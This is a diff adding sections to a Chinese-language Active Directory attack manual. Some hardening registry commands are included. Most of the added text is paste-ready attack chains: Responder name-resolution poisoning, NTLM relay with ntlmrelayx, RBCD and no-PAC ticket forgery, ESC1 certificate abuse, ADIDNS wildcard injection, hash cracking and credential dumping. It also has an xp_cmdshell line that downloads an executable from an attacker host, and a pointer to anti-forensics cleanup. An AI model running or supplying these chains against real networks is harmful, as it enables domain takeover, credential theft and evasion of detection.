@@ -60,6 +60,51 @@ Get-SmbServerConfiguration | Select RequireSecuritySignature, EnableSecuritySign
 | DHCPv6 | 546/547 udp | 客户端开 | 网卡取消 `Internet Protocol Version 6`，或交换机 DHCPv6 Guard |
 | ADIDNS 动态更新 | 389/636 + 53 | Secure only，域用户可建记录 | 区域 ACL 收紧 + 关闭 `Secure only` 之外的匿名更新 |
 
+**逐条开关的落地命令**（域内批量走 GPO/登录脚本，单机验证用 reg 直落）：
+
+```powershell
+# LLMNR：策略键优先（GPO 落在 Policies 分支，优先级压过本机默认）
+reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows NT\DNSClient" /v EnableMulticast /t REG_DWORD /d 0 /f
+reg query "HKLM\SOFTWARE\Policies\Microsoft\Windows NT\DNSClient" /v EnableMulticast
+# mDNS：同一分支下的 EnableMDNS（Win10 1703+ 才有这个值），Dnscache 侧再压一遍
+reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows NT\DNSClient" /v EnableMDNS /t REG_DWORD /d 0 /f
+reg add "HKLM\SYSTEM\CurrentControlSet\Services\Dnscache\Parameters" /v EnableMDNS /t REG_DWORD /d 0 /f
+Restart-Service Dnscache -Force
+# NBT-NS：按网卡 GUID 落 NetbiosOptions，0=按 DHCP 1=启用 2=禁用
+Get-ChildItem 'HKLM:\SYSTEM\CurrentControlSet\Services\NetBT\Parameters\Interfaces' |
+  Where-Object PSChildName -like 'Tcpip_*' |
+  ForEach-Object { Set-ItemProperty $_.PSPath -Name NetbiosOptions -Value 2 -Type DWord }
+reg query "HKLM\SYSTEM\CurrentControlSet\Services\NetBT\Parameters\Interfaces" /s /v NetbiosOptions
+# WPAD：winhttp 固定代理 + 关自动检测（AutoDetect 位 = DefaultConnectionSettings 第 9 字节 bit3）
+netsh winhttp set proxy proxy-server="[PROXY]:8080" bypass-list="*.corp.local;<local>"
+$k='HKCU:\Software\Microsoft\Windows\CurrentVersion\Internet Settings\Connections'
+$b=(Get-ItemProperty $k).DefaultConnectionSettings.Clone(); $b[8]=$b[8] -band 0xF7
+Set-ItemProperty $k DefaultConnectionSettings $b -Type Binary
+reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows\CurrentVersion\Internet Settings" /v DisableAutoProxy /t REG_DWORD /d 1 /f
+# DHCPv6 / IPv6：DisabledComponents=0xff 全关；0x20 只把 IPv4 提到优先，0x10 只关非隧道
+reg add "HKLM\SYSTEM\CurrentControlSet\Services\Tcpip6\Parameters" /v DisabledComponents /t REG_DWORD /d 0xff /f
+# ADIDNS：区域更新模式收成 Secure（域控上直改，改完从客户端验）
+Set-DnsServerPrimaryZone -Name '[DOM]' -DynamicUpdate Secure -ComputerName [DC]
+Get-DnsServerZone -Name '[DOM]' | Select ZoneName, DynamicUpdate, IsDsIntegrated
+```
+
+```bash
+# 反向核对：从攻击机看这些开关是不是真的关了——关了就没有流量给我
+sudo responder -I eth0 -A -v -vv | grep -E '\[(LLMNR|NBT-NS|MDNS)\]' | head
+sudo tcpdump -n -i eth0 -c 30 'udp port 5355 or udp port 137 or udp port 5353 or udp port 547'
+sudo nmap -sU -p137 --script nbstat 10.0.0.0/24 -oG - | grep -i 'NetBIOS name'
+```
+
+| 开关 | 最小可粘贴命令 | 生效时机 |
+|---|---|---|
+| LLMNR | `reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows NT\DNSClient" /v EnableMulticast /t REG_DWORD /d 0 /f` | 立即，注销后对所有用户生效 |
+| NBT-NS | `Set-ItemProperty ...\NetBT\Parameters\Interfaces\Tcpip_[GUID] NetbiosOptions 2` | 网卡重协商后（`ipconfig /release` + `renew`） |
+| mDNS | `EnableMDNS=0`（Policies + Dnscache 双写） | `Restart-Service Dnscache` 后 |
+| WPAD | `DisableAutoProxy=1` + `netsh winhttp set proxy` | 新进程；浏览器要重启 |
+| DHCPv6 | `DisabledComponents=0xff` | 重启 |
+| ADIDNS | `Set-DnsServerPrimaryZone -DynamicUpdate Secure` | 立即，跨 DC 复制等 AD 收敛 |
+
+
 ---
 
 ## 一、名称解析投毒
@@ -101,6 +146,50 @@ sudo responder -I eth0 -v                    # Responder.conf 里 NBTNS = On
 sudo responder -I eth0 --lm -v               # 强制 LM 降级：只有 XP/2003 段会真的降
 sudo responder -I eth0 --disable-ess -v      # 去 Extended Session Security，配合彩虹表
 ```
+
+```bash
+# 被动：Responder 的 NBT-NS 面（命令行没有独立开关，全在 conf 里）
+grep -nE '^(NBTNS|NBTNS-Auth|SMB|HTTP) *=' /opt/Responder/Responder.conf
+sed -i 's/^NBTNS *= *Off/NBTNS = On/; s/^NBTNS-Auth *= *Off/NBTNS-Auth = On/' /opt/Responder/Responder.conf
+sudo responder -I eth0 -A -v -vv          # 只观察：把被查的名字与来源 IP 全录下来
+sudo responder -I eth0 -v -t 1e           # 正式应答，TTL 30s，缩短假记录在名字缓存里的停留
+sudo responder -I eth0 -N FILESRV -v      # -N：只对指定名字应答（配 3.2 走 Kerberos 中继）
+```
+
+```bash
+# 主动：直接问谁在跑 NetBIOS（无需凭据，逐 IP 打 137/udp）
+nbtscan -r -v 10.0.0.0/24                 # -r 走 137 广播/单播，回 名字<后缀> / 用户 / 域
+nbtscan -h 10.0.0.5                       # 单机，回 <00>/<03>/<20> 全部注册名
+nbtscan -m -v 10.0.0.0/24 -o nbtscan.txt  # -m 打全名表、-o 落文件，随后按后缀挑目标
+nmap -sU -p137 -Pn --script nbstat 10.0.0.5
+sudo nmap -sU -p137 -Pn --script nbstat 10.0.0.0/24 -oG nbstat.gnmap | grep -i 'NetBIOS name'
+```
+
+```cmd
+:: [目标] 本机侧：谁注册了 NetBIOS 名、缓存里现在指向谁
+nbtstat -n                 :: 本机已注册名（有 <00> 才说明 NetBIOS 真在用）
+nbtstat -c                 :: 名字缓存——被投毒后这里出现 FILESRV -> [ATT]
+nbtstat -A 10.0.0.5        :: 按 IP 拉名字表
+nbtstat -a FILESRV         :: 按名字拉 IP 与名字表
+nbtstat -R                 :: 清缓存（做对照前先清）
+nbtstat -r                 :: 统计：应答计数在几十秒内暴涨=被投毒
+nbtstat -S 5               :: 当前 NetBIOS 会话表（5s 刷新）
+```
+
+```powershell
+# 关 NBT-NS（域内批量）：NetbiosOptions=2，网卡 GUID 逐个落，DHCP 下发也压不住
+Get-ChildItem 'HKLM:\SYSTEM\CurrentControlSet\Services\NetBT\Parameters\Interfaces' |
+  Where-Object PSChildName -like 'Tcpip_*' |
+  ForEach-Object { Set-ItemProperty $_.PSPath -Name NetbiosOptions -Value 2 -Type DWord }
+# 单网卡 reg 等价写法
+reg add "HKLM\SYSTEM\CurrentControlSet\Services\NetBT\Parameters\Interfaces\Tcpip_[GUID]" /v NetbiosOptions /t REG_DWORD /d 2 /f
+# 回读：0=按 DHCP 下发，1=启用，2=禁用
+Get-ChildItem 'HKLM:\SYSTEM\CurrentControlSet\Services\NetBT\Parameters\Interfaces' |
+  Select-Object PSChildName, @{n='NetbiosOptions';e={(Get-ItemProperty $_.PSPath).NetbiosOptions}}
+```
+
+**前置**：受害机 `NetBIOS over TCP/IP` 开着（`nbtstat -n` 里出现 `<00>` 记录）；与本机同广播域——137 不过路由器，跨段先在目标段落一台。
+
 **与 LLMNR 的差别**：NBT-NS 是 NetBIOS 名字（≤15 字符 + 1 字节后缀，扁平命名空间），走 137/udp 广播，只在"NetBIOS over TCP/IP"启用时发；LLMNR 是 DNS 名字、走 5355、支持 IPv6。后缀要认：`<00>` 工作站、`<20>` 文件服务、`<1B>` 域主浏览器、`<1C>` 域控组。NBT-NS 的应答里 `NB` 标志位带 authoritative 位，客户端只认第一个应答。
 
 **判据**：`[NBT-NS] Poisoned answer sent to 10.0.0.5 for name FILESRV (service: File Server)`。
@@ -113,6 +202,47 @@ sudo responder -I eth0 -A -v -vv             # 分析模式里能看到 [MDNS] �
 grep -n 'MDNS' /opt/Responder/Responder.conf  # MDNS = On / Off 在这切
 sudo responder -I eth0 -t 1e -v               # -t TTL：污染应答的存活时间（1e=30s，或 random）
 ```
+
+```bash
+# Responder 侧的 mDNS：只有 conf 开关，改完要重启进程才读到
+grep -nE '^(MDNS|MDNS-Auth) *=' /opt/Responder/Responder.conf
+sed -i 's/^MDNS *= *Off/MDNS = On/; s/^MDNS-Auth *= *Off/MDNS-Auth = On/' /opt/Responder/Responder.conf
+sudo responder -I eth0 -A -v -vv          # 只统计不应答：[MDNS] 行里看 .local 查询量
+systemctl stop avahi-daemon avahi-daemon.socket 2>/dev/null   # 上 Responder 前先停，否则 5353 抢不到
+sudo responder -I eth0 -v -vv             # 正式应答
+```
+
+```bash
+# 主动枚举：avahi（Linux/macOS 侧，吃 .local 才看得到东西）
+avahi-browse -a -t -r                          # -a 全类型 -t 列完就退 -r 解析成地址
+avahi-browse -atr | grep -Ei 'Workstation|_http|_ipp|_device-info'
+avahi-browse _http._tcp -t -r                   # 只找 Web 管理口
+avahi-browse _device-info._tcp -t -r            # 苹果 / IoT 设备信息
+avahi-resolve -n printer.local                  # 名字→地址：回 [ATT] 就是被投毒了
+avahi-resolve -a 10.0.0.5                       # 地址→名字
+avahi-daemon --check                            # 本地 avahi 状态（跑着就别指望 Responder 占 5353）
+```
+
+```bash
+# dns-sd（macOS 原生；Windows 装 Bonjour 后有同名二进制）
+dns-sd -B _services._dns-sd._udp local.    # 浏览全部服务类型
+dns-sd -B _http._tcp local.                # 浏览某类服务的实例列表
+dns-sd -L 'printer' _http._tcp local.      # 实例→主机名 + 端口
+dns-sd -G v4 printer.local                 # 直接查 A 记录（v4/v6 都支持）
+dns-sd -Q printer.local A                  # 低层查询，能看见应答源地址
+```
+
+```powershell
+# [目标] Windows 侧：1703+ 自带 mDNS 解析；策略键一关，组播查询就没了
+ping printer.local
+Get-DnsClientCache | Where-Object { $_.Entry -like '*.local' }
+reg add "HKLM\SOFTWARE\Policies\Microsoft\Windows NT\DNSClient" /v EnableMDNS /t REG_DWORD /d 0 /f
+reg add "HKLM\SYSTEM\CurrentControlSet\Services\Dnscache\Parameters" /v EnableMDNS /t REG_DWORD /d 0 /f
+Restart-Service Dnscache -Force
+```
+
+**前置**：目标真的在 5353 上发 `.local` 查询（macOS/Linux 打印发现、IoT 管理口、装了 Bonjour 的 Windows）；本机 avahi 已停，5353 没被自己占。
+
 mDNS 在 Responder 里没有独立命令行开关（不存在 `-m`，那是早期分支的写法），由 `Responder.conf` 的 `MDNS` 项在进程启动时一起拉起，端口 5353，组播 224.0.0.251 / ff02::fb，只应答 `.local` 名字。价值点是 macOS / Linux 打印发现、`.local` 主机名互解、部分 IoT 管理口；Windows 侧命中率低于 LLMNR，先 `-A` 看再决定开不开。
 
 **判据**：`[MDNS] Poisoned answer sent to 10.0.0.5 for name printer.local`。
@@ -245,6 +375,14 @@ arping -D -I eth0 10.0.0.1                       # 网关 IP 是否被重复占�
 nslookup wpad.[DOM]                              # 从受害机解一次，看落到哪
 ```
 
+```bash
+# 落 pcap 再拆：谁在替哪些名字应答，一次算清
+sudo tcpdump -n -i eth0 -w /tmp/poison.pcap 'udp port 5355 or udp port 137 or udp port 5353'
+sudo tshark -r /tmp/poison.pcap -Y 'nbns.flags.response==1' -T fields -e ip.src -e nbns.name \
+  | sort | uniq -c | sort -rn | head -20
+sudo tshark -r /tmp/poison.pcap -Y 'dns.flags.response==1' -T fields -e ip.src -e dns.qry.name | head -20
+```
+
 | 协议 | 正常样子 | 被投毒的样子 |
 |---|---|---|
 | LLMNR | 查询多播发出后无声，或由真实主机的单播应答（延迟 ≥1ms） | 应答 <1ms 到达、来自与名字无关的 IP、源端口固定 5355 |
@@ -278,6 +416,33 @@ NTLM 是挑战-应答：服务端发 8 字节 challenge，客户端用自己密�
 | HTTP/ADCS | IIS 未开 Extended Protection，`certsrv` 匿名可达 | `appcmd list config` 看 `extendedProtection.tokenChecking` |
 | MSSQL | 未开强制加密/EPA，中继身份是 sysadmin | 直接 `-q "select @@version"` 试 |
 | RDP | 关 NLA | `nxc rdp [TGT]` 看 `NLA: False` |
+
+三个条件逐条自测，缺哪条补哪条，别拿中继去撞：
+
+```bash
+# 条件 1：认证会不会落到我这台
+sudo responder -I eth0 -A -v -vv          # 5 分钟内出现 [LLMNR]/[NBT-NS]/[MDNS] 才算有流量
+sudo tcpdump -n -i eth0 -c 50 'udp port 5355 or udp port 137 or udp port 5353'
+# 条件 2：落点收不收 NTLM、要不要签名/通道绑定
+nxc smb 10.0.0.0/24 --gen-relay-list relay.txt
+nmap -p445 --script smb2-security-mode 10.0.0.0/24 | grep -B1 'not required'
+nxc ldap [DC] -u '[USER]' -p '[PASS]' -M ldap-checker
+curl -sI http://ca.[DOM]/certsrv/ | head -3
+# 条件 3：中继身份在目标上有没有权限（先拿一枚已知账号做基线）
+nxc smb 10.0.0.20 -u '[USER]' -p '[PASS]' --groups
+nxc mssql db01.[DOM] -u '[USER]' -p '[PASS]' -q "SELECT IS_SRVROLEMEMBER('sysadmin')"
+nxc rdp 10.0.0.20 -u '[USER]' -p '[PASS]'
+```
+
+```powershell
+# [目标] 进不去域控时，在成员机上读等价值
+Get-SmbServerConfiguration | Select RequireSecuritySignature, EnableSecuritySignature
+reg query "HKLM\SYSTEM\CurrentControlSet\Services\NTDS\Parameters" /v LDAPServerIntegrity
+reg query "HKLM\SYSTEM\CurrentControlSet\Services\NTDS\Parameters" /v LdapEnforceChannelBinding
+whoami /groups | findstr /i "Domain Admins Enterprise Admins Domain Controllers"
+```
+
+**判据**：三条都有正面证据才动手——条件 1 抓到 `[LLMNR]`/`[NBT-NS]` 行、条件 2 的 `relay.txt` 非空或 `LDAPServerIntegrity=1`、条件 3 的账号在落点回 `SUCCEED`。条件 3 空着就先回 1.x 攒身份。
 
 ### 2.2 ntlmrelayx 完整用法
 
@@ -328,6 +493,14 @@ nmap -p445 --script smb2-security-mode 10.0.0.0/24 | grep -B1 'not required'
 ntlmrelayx.py -tf relay.txt -smb2support -l /tmp/loot           # 默认动作：dump 落点
 ntlmrelayx.py -t smb://10.0.0.20 -smb2support -c 'whoami /priv' # 命令执行
 ntlmrelayx.py -t smb://10.0.0.20 -smb2support -e /tmp/beacon.exe
+```
+
+```bash
+# 落点筛选：谁的中继身份真能落地
+nxc smb 10.0.0.20 -u '' -p '' --shares
+nxc smb relay.txt -u '[USER]' -p '[PASS]' --local-group Administrators
+ntlmrelayx.py -tf relay.txt -smb2support --enum-local-admins -l /tmp/loot   # 身份不是管理员时只枚举
+ntlmrelayx.py -tf relay.txt -smb2support --dump-laps --dump-gmsa -l /tmp/loot
 ```
 
 **成功后三种动作的差别**：中继身份是目标本地管理员时，SMB attack 默认就把 SAM/LSA 拉到 `-l` 目录（不需要额外开关）；`--dump-lsa` 只拉 LSA secrets、`--dump-laps` 拉 LAPS 密码、`--dump-gmsa` 拉组托管服务账号、`--dump-hashes` 只把 hash 打到控制台。`-c` 走服务创建执行单条命令（噪音中等），`-e` 上传 exe 再执行（要可写的落点）。`--dump-sam` 不是 impacket 的参数名——那是 netexec/crackmapexec 的 `--sam`，中继侧用默认 dump 或 `--dump-hashes`。身份不是管理员时只能 `--enum-local-admins` 枚举谁在管理员组。
@@ -401,6 +574,12 @@ IIS 侧要看 EPA 是否被打开：
 ntlmrelayx.py -t mssql://db01.[DOM] -smb2support -q "SELECT @@version"
 ntlmrelayx.py -t mssql://db01.[DOM] -smb2support -q "EXEC master..xp_cmdshell 'whoami /all'"
 ntlmrelayx.py -t mssql://db01.[DOM] -smb2support -q "EXEC sp_configure 'show advanced options',1; RECONFIGURE;"
+```
+
+```bash
+ntlmrelayx.py -t mssql://db01.[DOM] -smb2support -q "SELECT name FROM sys.databases"
+ntlmrelayx.py -t mssql://db01.[DOM] -smb2support -q "SELECT IS_SRVROLEMEMBER('sysadmin'), SUSER_NAME()"
+ntlmrelayx.py -t mssql://db01.[DOM] -smb2support -q "EXEC master..xp_cmdshell 'certutil -urlcache -f http://[ATT]/a.exe C:\Windows\Temp\a.exe'"
 ```
 MSSQL 默认接受 NTLM 且 Extended Protection 常年关着，是最稳的中继落点之一。要执行系统命令得先开 `xp_cmdshell`（要有 sysadmin 才能开）：
 
@@ -494,6 +673,38 @@ cmd /c start \\10.0.0.66@SSL\share
 3. **无 PAC 票据**：`ticketer.py -nopac -nthash [KRBTGT] -domain-sid [SID] -domain [DOM] administrator`，用于服务端不校验 PAC 的场景；配合 `-extra-sid 'S-1-5-21-...-519'` 拿域管组。
 4. **证书链取代中继**：ESC1（可控 SAN 的模板）直接 `certipy req -upn administrator@[DOM] -template [VULN-TEMPLATE] -ca [CA]`，比 ESC8 少一次强制认证。
 
+```bash
+# 1) RBCD 直写（对目标机器对象有 GenericWrite / WriteProperty）
+rbcd.py -u '[USER]' -p '[PASS]' -delegate-from 'FAKE$' -delegate-to 'WS01$' -action write -dc-ip [DC]
+getST.py -spn cifs/ws01.[DOM] -impersonate administrator '[DOM]/FAKE$:pentest123' -dc-ip [DC]
+export KRB5CCNAME=administrator.ccache && secretsdump.py -k -no-pass ws01.[DOM]
+rbcd.py -u '[USER]' -p '[PASS]' -delegate-to 'WS01$' -action flush -dc-ip [DC]        # 收尾清属性
+
+# 2) SPN 注入 + S4U（对账号有 WriteSPN）
+addspn.py -u '[DOM]\[USER]' -p '[PASS]' -t 'svc_sql' -s 'cifs/ws01.[DOM]' [DC]
+getST.py -spn cifs/ws01.[DOM] -impersonate administrator '[DOM]\[USER]:[PASS]' -dc-ip [DC]
+addspn.py -u '[DOM]\[USER]' -p '[PASS]' -t 'svc_sql' -r 'cifs/ws01.[DOM]' [DC]        # 删回原 SPN
+
+# 3) 无 PAC 票据（服务端不校验 PAC 时）
+ticketer.py -nopac -nthash [KRBTGT] -domain-sid [SID] -domain [DOM] \
+  -extra-sid 'S-1-5-21-[DOMSID]-512,S-1-5-21-[DOMSID]-519' administrator
+export KRB5CCNAME=administrator.ccache && nxc smb dc.[DOM] -k --no-pass
+
+# 4) 证书链取代中继（ESC1：模板允许我填 SAN）
+certipy req -u '[USER]@[DOM]' -p '[PASS]' -ca [CA] -template [VULN-TEMPLATE] \
+  -upn administrator@[DOM] -dc-ip [DC]
+certipy auth -pfx administrator.pfx -dc-ip [DC]
+```
+
+```bash
+# 选哪条：先看手上到底是什么权，别猜
+nxc ldap [DC] -u '[USER]' -p '[PASS]' --find-delegation
+certipy find -u '[USER]@[DOM]' -p '[PASS]' -dc-ip [DC] -vulnerable -stdout | grep -E 'ESC[0-9]+'
+bloodhound-python -u '[USER]' -p '[PASS]' -d [DOM] -ns [DC] -c All --zip
+```
+
+**判据**：`getST` 落出 `.ccache` 且 `secretsdump -k -no-pass` 回 `Administrator:500:`；或 `certipy auth` 回 `Got TGT`。四条全空说明目标既没有可写的对象也没有弱模板，回中继侧走 2.5。
+
 ### 3.2 krbrelayx：中继 Kerberos 而不是 NTLM
 
 ```bash
@@ -522,6 +733,12 @@ nxc smb 10.0.0.0/24 --gen-relay-list relay.txt          # 只写"签名未强制
 nxc smb 10.0.0.0/24 -u '' -p '' | grep -i 'signing'     # 逐台看 signing:True/False
 nmap -p445 --script smb2-security-mode 10.0.0.0/24 -oG smb-signing.txt
 ```
+
+```bash
+# 带凭据复核：认证态下的签名结论才决定中继落不落地
+nxc smb 10.0.0.0/24 -u '[USER]' -p '[PASS]' --gen-relay-list relay-auth.txt
+nmap -Pn -p445 --script smb2-security-mode,smb2-capabilities 10.0.0.20
+```
 ```powershell
 # [目标] Windows 侧读法与加固侧写法
 Get-SmbServerConfiguration | Select RequireSecuritySignature, EnableSecuritySignature
@@ -538,6 +755,28 @@ nxc smb 10.0.0.20 -u '' -p '' -M ms17010
 smbclient -L //10.0.0.20 -m NT1 -N
 rpcclient -U '' -N 10.0.0.20 -c 'srvinfo'
 ```
+
+```bash
+# 抓 NTLMv1：固定挑战 + LM 降级，拿到直接进彩虹表
+sudo responder -I eth0 --lm --disable-ess -v
+hashcat -m 5500 /opt/Responder/logs/*NTLMv1*.txt /usr/share/wordlists/rockyou.txt -O
+hashcat -m 5500 ntlmv1.txt --hex-charset -a 3 ?b?b?b?b?b?b?b?b
+# 匿名面：guest / 空会话能读到的东西
+enum4linux-ng -A 10.0.0.20 | tee enum4linux.txt
+rpcclient -U '' -N 10.0.0.20 -c 'enumdomusers;enumdomgroups;querydominfo;lsaquery'
+```
+
+```powershell
+# [目标] 侧读法与关法
+Get-SmbServerConfiguration | Select EnableSMB1Protocol, EnableSMB2Protocol
+Get-WindowsOptionalFeature -Online -FeatureName SMB1Protocol | Select FeatureName, State
+Disable-WindowsOptionalFeature -Online -FeatureName SMB1Protocol -NoRestart
+Set-SmbServerConfiguration -EnableSMB1Protocol $false -Force
+reg query "HKLM\SYSTEM\CurrentControlSet\Services\LanmanServer\Parameters" /v SMB1
+reg query "HKLM\SYSTEM\CurrentControlSet\Services\mrxsmb10" /v Start
+```
+
+**判据**：`smb-protocols` 回 `SMBv1: true`；`smbclient -m NT1` 能列共享；`nxc -M ms17010` 回 `VULNERABLE`。
 SMBv1 的四个用途：协商出 NTLMv1（配 Responder 固定挑战直接彩虹表）；无签名的会话天然可中继；MS17-010 一条路直落 SYSTEM；guest 匿名枚举共享与用户。加固侧关特性（`Disable-WindowsOptionalFeature -Online -FeatureName SMB1Protocol`）。
 
 ### 4.3 共享权限与凭据收割
@@ -551,6 +790,14 @@ smbclient //10.0.0.20/SYSVOL -U '[DOM]/[USER]%[PASS]' -c 'recurse ON; prompt OFF
 nxc smb 10.0.0.20 -u '[USER]' -p '[PASS]' -M gpp_password
 nxc smb 10.0.0.20 -u Administrator -H '[NTLM]' --sam --lsa      # 本地管理员才有
 ```
+
+```bash
+# 只读侦察：不动文件，先看谁能读、谁在线
+nxc smb 10.0.0.0/24 -u '[USER]' -p '[PASS]' --shares --continue-on-success | grep -i 'READ'
+nxc smb 10.0.0.20 -u '[USER]' -p '[PASS]' -M lsassy -o METHOD=comsvcs   # 有本地管理员时直接拉会话凭据
+smbmap -H 10.0.0.20 -u '[USER]' -p '[PASS]' --download 'IT\scripts\deploy.ps1'
+```
+
 收割清单（优先级从上到下）：SYSVOL 里 `Groups.xml`/`Services.xml` 的 `cpassword`；`unattend.xml`/`sysprep.inf` 里的 `AutoLogon`；`web.config` 的 `connectionString`；部署脚本里的明文 `net use`；`.kdbx`/`.ovpn`/`.rdp`/私钥；`NTUSER.DAT` 与 `Credential` 目录；备份目录里的 SAM/NTDS 副本。
 
 ---
@@ -607,6 +854,29 @@ nxc smb 10.0.0.20 -u Administrator -H '[NTLM]' --sam --lsa      # 本地管理�
 6. **加触发**：给用户发 `searchConnector-ms` 或 `\\[ATT]\share` 链接（2.9），或在同段跑 `bettercap` 把 SMB 流量引过来，制造更多认证。
 7. **兑现**：`-l` 目录的 SAM hash → `nxc smb [TGT] -u Administrator -H '[NTLM]' --sam`；SOCKS 会话 → `proxychains4 smbclient //[TGT]/C$`。拿到第一台后转 `credential-lateral/CREDENTIAL-LATERAL-MANUAL.md` 做本地凭据提取。
 
+整条链可整段贴，变量先填：
+
+```bash
+ATT=[ATT]; IF=eth0; SEG=10.0.0.0/24; TGT=[TGT]
+sudo responder -I $IF -A -v -vv | tee /tmp/recon.log                      # 1) 探流
+grep -cE '\[(LLMNR|NBT-NS|MDNS)\]' /tmp/recon.log
+sudo responder -I $IF -wPv | tee /tmp/poison.log                          # 2) 投毒
+ls -l /opt/Responder/logs/*NTLMv2*.txt
+hashcat -m 5600 /opt/Responder/logs/SMB-NTLMv2-*.txt /usr/share/wordlists/rockyou.txt \
+  -r /usr/share/hashcat/rules/best64.rule -O --potfile-path /tmp/pot       # 3) 破解，10 分钟为止
+sed -i 's/^SMB *= *On/SMB = Off/; s/^HTTP *= *On/HTTP = Off/' /opt/Responder/Responder.conf  # 4) 让端口
+nxc smb $SEG --gen-relay-list relay.txt
+ntlmrelayx.py -tf relay.txt -smb2support -socks -l /tmp/loot -of /tmp/relay.out              # 5) 中继
+nxc smb $TGT -u Administrator -H '[NTLM]' --sam --lsa                     # 7) 兑现
+proxychains4 -q smbclient //$TGT/C$ -U 'CORP/alice%x'
+```
+
+```bash
+# 补触发（第 6 步）：不靠等用户，自己造认证
+pkill -f Responder.py && sudo ntlmrelayx.py -tf relay.txt -smb2support -socks -l /tmp/loot
+sudo bettercap -iface $IF -eval "set arp.spoof.targets $TGT; set arp.spoof.fullduplex true; arp.spoof on; net.sniff on"
+```
+
 ### 7.2 链 2：mitm6 + relay 到 LDAP → 建机器账号 → RBCD → 域控
 
 1. **前置核查**：`nxc ldap [DC] -u '[USER]' -p '[PASS]' -M maq` 看配额 ≥1；`reg query ... LDAPServerIntegrity` 看是否 <2。两项都过 → 第 2 步；签名强制 → 转 2.5 ESC8。
@@ -615,6 +885,27 @@ nxc smb 10.0.0.20 -u Administrator -H '[NTLM]' --sam --lsa      # 本地管理�
 4. **兑现 RBCD**：`getST.py -spn cifs/ws01.[DOM] -impersonate administrator '[DOM]/FAKE$:pentest123' -dc-ip [DC]` → `export KRB5CCNAME=administrator.ccache` → `secretsdump.py -k -no-pass ws01.[DOM]`。拿到本地管理员 → 第 5 步。
 5. **升到域控**：在 `ws01` 上重跑 `bloodhound-python`，找指向 DC 的 ACL 边或 `Domain Controllers` OU 的写权；没有就 `certipy find -vulnerable` 找 ESC1/ESC8，或对 DC 做 `PetitPotam` + `--escalate-user` 二轮中继。
 6. **收口**：`secretsdump.py -just-dc-ntlm` 落 `krbtgt`；RBCD 属性清空（`rbcd.py -action flush`），机器账号删除，DNS 里 `wpad` 记录删掉（1.5 的 `dnstool -a remove`）。
+
+整条链可整段贴：
+
+```bash
+DC=[DC]; DOM=[DOM]; ATT=[ATT]; IFC=eth0
+nxc ldap $DC -u '[USER]' -p '[PASS]' -M maq                        # 1) 机器账号配额
+nxc ldap $DC -u '[USER]' -p '[PASS]' -M ldap-checker               # 1) 签名 / 通道绑定
+sudo mitm6 -d $DOM -i $IFC -v | tee /tmp/mitm6.log                 # 2) 抢 DNS
+sudo ntlmrelayx.py -6 -t ldaps://$DC -wh wpad.$DOM -l /tmp/loot -smb2support \
+  --add-computer FAKE pentest123 --delegate-access | tee /tmp/relay.log   # 3) 建号 + RBCD
+getST.py -spn cifs/ws01.$DOM -impersonate administrator "$DOM/FAKE\$:pentest123" -dc-ip $DC  # 4) 兑现
+export KRB5CCNAME=administrator.ccache && secretsdump.py -k -no-pass ws01.$DOM
+rbcd.py -u '[USER]' -p '[PASS]' -delegate-to 'WS01$' -action flush -dc-ip $DC   # 6) 清属性
+```
+
+```bash
+# 第 5 步升域控前的定位：谁对我新控的这台有写权
+bloodhound-python -u '[USER]' -p '[PASS]' -d $DOM -ns $DC -c All --zip
+nxc ldap $DC -u '[USER]' -p '[PASS]' --find-delegation
+certipy find -u '[USER]@[DOM]' -p '[PASS]' -dc-ip $DC -vulnerable -stdout | grep -E 'ESC[0-9]+'
+```
 
 ### 7.3 链 3：DC 上 ADIDNS 写 `*` → 全域流量过我这 → 钓鱼/响应器
 
@@ -625,6 +916,28 @@ nxc smb 10.0.0.20 -u Administrator -H '[NTLM]' --sam --lsa      # 本地管理�
 5. **定向用**：把 `*` 只留给解析型钓鱼——受害者点 `\\filesrv\hr` 这类不存在的名字，认证直接落我这；或用 `wpad` 走 1.4 的 WPAD 代理链收代理认证。
 6. **横向放大**：拿到的机器账号 hash 可做 `-t ldap://` 二轮中继（2.4），或用 `--add-computer` 建账号；`*` 记录保留 24 小时内保持流量入口。
 7. **清场**：`dnstool.py -a remove -r '*' --zone [DOM] [DC]`；`pkill responder`；DC 上 5136 会留痕，按 `anti-forensics/ANTI-FORENSICS-MANUAL.md` 处理。
+
+整条链可整段贴：
+
+```bash
+cd /opt/krbrelayx
+DC=[DC]; DOM=[DOM]; ATT=[ATT]; U='[USER]'; P='[PASS]'
+adidnsdump -u "$DOM\\$U" -p "$P" $DC                                        # 1) 看 zone 里有没有 *
+python3 dnstool.py -u "$DOM\\$U" -p "$P" -a add -r '*' -d $ATT -t A --zone $DOM $DC   # 2) 写 *
+python3 dnstool.py -u "$DOM\\$U" -p "$P" -a query -r '*' --zone $DOM $DC     # 3) 留证明
+sudo responder -I eth0 -wPv | tee /tmp/poison.log                            # 4) 收认证
+sudo ntlmrelayx.py -tf relay.txt -smb2support -socks -l /tmp/loot
+python3 dnstool.py -u "$DOM\\$U" -p "$P" -a remove -r '*' --zone $DOM $DC    # 7) 清场
+pkill -f Responder.py; ip neigh flush all
+```
+
+```bash
+# 第 3 步的验证与第 5 步的定向用法
+nslookup randomname.$DOM            # [目标] 侧：回 $ATT 就通了
+nslookup wpad.$DOM                  # 走 1.4 的 WPAD 链
+nxc smb $ATT -u '' -p '' --shares   # 反向确认自己这台在收认证（共享列表应只有自己的伪服务）
+ss -lntup | grep -E ':(53|80|137|139|389|445|5353)\b'   # 端口都在自己手里=没被别人抢
+```
 
 ---
 
